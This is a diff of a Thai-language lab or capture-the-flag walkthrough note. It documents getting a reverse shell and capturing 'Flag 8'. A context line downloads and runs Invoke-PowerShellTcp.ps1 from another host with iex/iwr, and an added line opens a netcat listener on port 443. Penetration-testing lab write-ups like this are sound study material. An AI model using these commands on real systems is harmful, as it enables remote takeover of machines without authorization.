@@ -39,7 +39,7 @@ powershell.exe iex (iwr http://172.16.100.68/Invoke-PowerShellTcp.ps1 -UseBasicP
 
 เปิด listening รอ revshell
 ```powershell 
-.\nc.exe -lvnp ภภ-
+.\nc.exe -lvnp 443
 ```
 ![[Pasted image 20260823173834.png]]
 
@@ -60,4 +60,9 @@ netsh advfirewall show allprofiles state #ดูว่าปิดจริง�
 สั่ง Build แล้วเข้าไปดู output
 ![[Pasted image 20260823174446.png]]
 
+ได้ Shell
+![[Pasted image 20260823181652.png]]
 
+[[Flag 8]]
+
+![[Pasted image 20260823181747.png]]
